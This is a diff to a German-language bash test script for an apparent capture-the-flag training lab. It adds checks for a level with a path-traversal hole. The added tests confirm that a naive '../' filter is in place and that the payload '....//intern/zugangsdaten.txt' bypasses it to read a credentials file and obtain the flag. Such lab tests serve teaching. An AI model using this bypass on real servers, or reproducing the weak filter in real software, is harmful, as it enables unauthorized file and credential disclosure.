@@ -64,6 +64,24 @@ page=$(curl -s -b "l2_member=$text_true" "$BASE/level2/?page=admin")
 if [ -z "$(flag_of <<<"$page")" ]; then ok "\"true\" als Text reicht nicht"; else bad "String-Vergleich zu locker"; fi
 if grep -q 'Level 2 gelöst' <<<"$(submit "$J" 2 "$flag")"; then ok "richtige Flag akzeptiert"; else bad "richtige Flag abgelehnt"; fi
 
+echo "Level 3"
+J="$WORK/l3"
+doc() { curl -s -b "$J" -c "$J" -G --data-urlencode "datei=$1" "$BASE/level3/"; }
+page=$(doc liesmich.txt)
+if grep -q 'intern/' <<<"$page" && [ -z "$(flag_of <<<"$page")" ]; then
+    ok "öffentliche Datei lesbar, verrät den Ordner"; else bad "liesmich.txt"; fi
+page=$(doc ../intern/zugangsdaten.txt)
+if grep -q 'nicht gefunden: oeffentlich/intern/zugangsdaten.txt' <<<"$page" && [ -z "$(flag_of <<<"$page")" ]; then
+    ok "einfaches ../ wird entfernt (Fehlermeldung zeigt den Pfad)"; else bad "Filter fehlt"; fi
+page=$(doc /var/lab/level3/intern/zugangsdaten.txt)
+if grep -q 'Ungültiger Dateiname' <<<"$page"; then ok "absoluter Pfad abgelehnt"; else bad "absoluter Pfad"; fi
+page=$(doc ....//....//level1.sqlite)
+if [ -z "$(flag_of <<<"$page")" ]; then ok "Flags anderer Level nicht lesbar"; else bad "Flag von Level 1 lesbar"; fi
+page=$(doc ....//intern/zugangsdaten.txt)
+flag=$(flag_of <<<"$page")
+if [ -n "$flag" ]; then ok "....// umgeht den Filter und liefert die Flag"; else bad "Exploit funktioniert nicht"; fi
+if grep -q 'Level 3 gelöst' <<<"$(submit "$J" 3 "$flag")"; then ok "richtige Flag akzeptiert"; else bad "richtige Flag abgelehnt"; fi
+
 echo
 if [ "$fails" -eq 0 ]; then echo "Alle Prüfungen bestanden."; else echo "$fails Prüfung(en) fehlgeschlagen."; fi
 exit "$fails"
